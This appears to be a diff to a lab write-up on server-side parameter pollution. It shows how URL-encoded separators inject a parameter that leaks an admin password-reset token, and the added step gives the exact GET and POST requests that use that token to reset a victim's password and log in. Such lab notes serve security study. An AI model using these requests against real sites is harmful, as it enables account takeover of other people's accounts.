@@ -17,5 +17,6 @@
 ### Server-side parameter pollution
 - The front-end builds an internal/back-end API request from your input. Inject extra params to tamper with it.
 - URL-encode the separators so they survive into the back-end query: `&` -> `%26`, `#` -> `%23`, `=` -> `%3d`.
-- Here: override `field=email` with `field=reset_token` and truncate the rest with `#` -> response returns the admin reset token -> reset the password.
+- Here: override `field=email` with `field=reset_token` and truncate the rest with `#` -> response returns the admin reset token.
+- Step 2 (finish the lab): take the leaked token and open the reset page with it, `GET /forgot-password?temp-forgot-password-token=<token>`, then `POST /forgot-password?temp-forgot-password-token=<token>` with body `temp-forgot-password-token=<token>&username=<victim>&new-password-1=X&new-password-2=X` -> `302 /` -> log in as that user.
 - Recon: try appending `%26`, `%23`, `%3d` and watch for changed/verbose responses or new fields.
